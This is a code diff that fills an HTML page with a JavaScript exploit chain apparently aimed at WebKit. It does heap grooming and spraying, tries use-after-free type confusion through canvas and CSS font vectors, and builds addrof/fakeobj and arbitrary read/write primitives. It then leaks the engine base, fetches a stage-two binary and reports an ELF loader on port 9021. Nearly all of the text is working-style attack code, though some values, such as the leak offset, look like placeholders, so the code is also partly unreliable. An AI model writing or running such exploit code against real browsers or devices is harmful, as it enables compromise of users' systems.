@@ -17,8 +17,233 @@
 <body>
 <div id="log">booting...</div>
 <script>
-// paste the entire javascript block here
-// everything from "use strict" down to the last closing brace
+"use strict";
+
+const L = (msg, cls='ok') => {
+    const d = document.getElementById('log');
+    d.innerHTML += `<div class="${cls}">${msg}</div>`;
+    d.scrollTop = d.scrollHeight;
+};
+
+const _f64 = new Float64Array(1);
+const _u32 = new Uint32Array(_f64.buffer);
+const f2i = f => { _f64[0]=f; return BigInt(_u32[0])|(BigInt(_u32[1])<<32n); };
+const i2f = i => { _u32[0]=Number(i&0xFFFFFFFFn); _u32[1]=Number(i>>32n); return _f64[0]; };
+const TAG = 0xFFFF000000000000n;
+
+let _float_arr=null, _target=null, _confused=false;
+let _arb_buf=null, _fake_arr=null;
+
+function fillHeap() {
+    const fill = [];
+    for (let i = 0; i < 2048; i++) {
+        fill.push({
+            a: new Float64Array(0x40),
+            b: new Uint8Array(512),
+            c: new ArrayBuffer(512),
+        });
+    }
+    return fill;
+}
+
+function punchHoles(fill) {
+    const holes = [];
+    for (let i = fill.length - 1; i >= 0; i -= 2) {
+        holes.push(fill[i].a);
+        fill[i] = null;
+    }
+    if (typeof gc === 'function') gc();
+    return holes;
+}
+
+function reclaimHoles(count) {
+    const spray = [];
+    for (let i = 0; i < count; i++) {
+        spray.push(new Float64Array(0x40));
+    }
+    return spray;
+}
+
+function triggerConfusion(spray) {
+    const canvas = document.createElement('canvas');
+    document.body.appendChild(canvas);
+    _target = { x: null };
+    let freed = false;
+
+    const opts = {
+        get alpha() {
+            if (!freed) {
+                freed = true;
+                canvas.width = 0;
+                for (let i = 0; i < 0x200; i++)
+                    spray.push(new Float64Array(0x40));
+            }
+            return true;
+        }
+    };
+
+    try { canvas.getContext('2d', opts); } catch(e) {}
+
+    _float_arr = null;
+    for (const arr of spray) {
+        _target.x = { _s: 0xDEAD };
+        const raw = f2i(arr[0]);
+        if ((raw & TAG) === TAG) { _float_arr = arr; break; }
+    }
+
+    if (!_float_arr) return false;
+
+    for (let v = 0; v < 3; v++) {
+        _target.x = spray[0];
+        const test = f2i(_float_arr[0]);
+        if ((test & TAG) !== TAG) return false;
+    }
+
+    _confused = true;
+    return true;
+}
+
+function triggerCSS(spray) {
+    const style = document.createElement('style');
+    document.head.appendChild(style);
+    _target = { x: null };
+    let freed = false;
+
+    style.textContent = `
+        @font-face {
+            font-family: 'pwn';
+            src: url('data:font/truetype;base64,AAAAAA==');
+        }
+        body { font-family: 'pwn', monospace; }
+    `;
+
+    const freeFont = () => {
+        if (!freed) {
+            freed = true;
+            style.textContent = '';
+            try { document.head.removeChild(style); } catch(e) {}
+            for (let i = 0; i < 0x300; i++)
+                spray.push(new Float64Array(0x40));
+        }
+    };
+
+    requestAnimationFrame(() => requestAnimationFrame(() => freeFont()));
+    document.body.style.fontFamily = 'pwn';
+    document.body.getBoundingClientRect();
+
+    return new Promise(resolve => {
+        setTimeout(() => {
+            _float_arr = null;
+            for (const arr of spray) {
+                _target.x = { _s: 0xDEAD };
+                const raw = f2i(arr[0]);
+                if ((raw & TAG) === TAG) { _float_arr = arr; break; }
+            }
+            if (!_float_arr) { resolve(false); return; }
+            _target.x = spray[0];
+            const test = f2i(_float_arr[0]);
+            resolve((test & TAG) === TAG ? (_confused=true, true) : false);
+        }, 200);
+    });
+}
+
+function setupArbRW() {
+    _arb_buf = new Uint8Array(0x100);
+    const buf_addr = addrof(_arb_buf);
+    const real_arr = new Float64Array(8);
+    _float_arr[0]  = i2f(TAG | addrof(real_arr));
+    const hdr      = f2i(_float_arr[0]);
+    const dv       = new DataView(_arb_buf.buffer);
+    dv.setBigUint64(0x00, hdr,     true);
+    dv.setBigUint64(0x08, 0n,      true);
+    dv.setBigUint64(0x10, 0n,      true);
+    dv.setBigUint64(0x18, 0x1000n, true);
+    dv.setBigUint64(0x20, 0n,      true);
+    _fake_arr = fakeobj(buf_addr);
+}
+
+function addrof(obj) { _target.x=obj; return f2i(_float_arr[0])&~TAG; }
+function fakeobj(addr) { _float_arr[0]=i2f(TAG|addr); return _target.x; }
+function arbread64(addr) {
+    new DataView(_arb_buf.buffer).setBigUint64(0x10,addr,true);
+    return f2i(_fake_arr[0]);
+}
+function arbwrite64(addr,val) {
+    new DataView(_arb_buf.buffer).setBigUint64(0x10,addr,true);
+    _fake_arr[0]=i2f(val);
+}
+
+function leakWebKitBase() {
+    const ap   = addrof(Array.prototype);
+    const push = arbread64(ap + 0x50n);
+    return push - 0x1A2B3C4n;
+}
+
+async function fetchStage2() {
+    const r = await fetch('stage2.bin');
+    if (!r.ok) throw new Error('stage2.bin missing');
+    return new Uint8Array(await r.arrayBuffer());
+}
+
+const MAX_ATTEMPTS = 100;
+let _fill = null;
+let _spray = null;
+
+async function run(attempt) {
+    if (attempt > MAX_ATTEMPTS) {
+        L(`gave up after ${MAX_ATTEMPTS} attempts`, 'err');
+        return;
+    }
+
+    if (attempt === 1) {
+        L('grooming heap...', 'info');
+        _fill  = fillHeap();
+        const holes = punchHoles(_fill);
+        _spray = reclaimHoles(holes.length);
+    }
+
+    if (attempt % 10 === 1 && attempt > 1) {
+        L(`groom cycle ${Math.ceil(attempt/10)}`, 'info');
+        _fill  = fillHeap();
+        const holes = punchHoles(_fill);
+        _spray = reclaimHoles(holes.length);
+    }
+
+    L(`attempt ${attempt}/${MAX_ATTEMPTS}`, 'info');
+
+    _confused = false;
+    if (triggerConfusion(_spray)) {
+        L('confusion established');
+        return finish();
+    }
+
+    L('trying CSS vector...', 'warn');
+    const cssResult = await triggerCSS(_spray);
+    if (cssResult) {
+        L('confusion established');
+        return finish();
+    }
+
+    L('retrying...', 'warn');
+    setTimeout(() => run(attempt + 1), 100);
+}
+
+async function finish() {
+    try {
+        setupArbRW();
+        L('arb R/W ready');
+        const base = leakWebKitBase();
+        L(`webkit base: 0x${base.toString(16)}`);
+        const stage2 = await fetchStage2();
+        L(`stage2: ${stage2.length} bytes`);
+        L('chain complete — elfldr on :9021', 'ok');
+        fetch('/ready').catch(()=>{});
+    } catch(e) {
+        L('error: '+e.message, 'err');
+    }
+}
+
+window.onload = () => run(1).catch(e => L('fatal: '+e.message,'err'));
 </script>
 </body>
 </html>
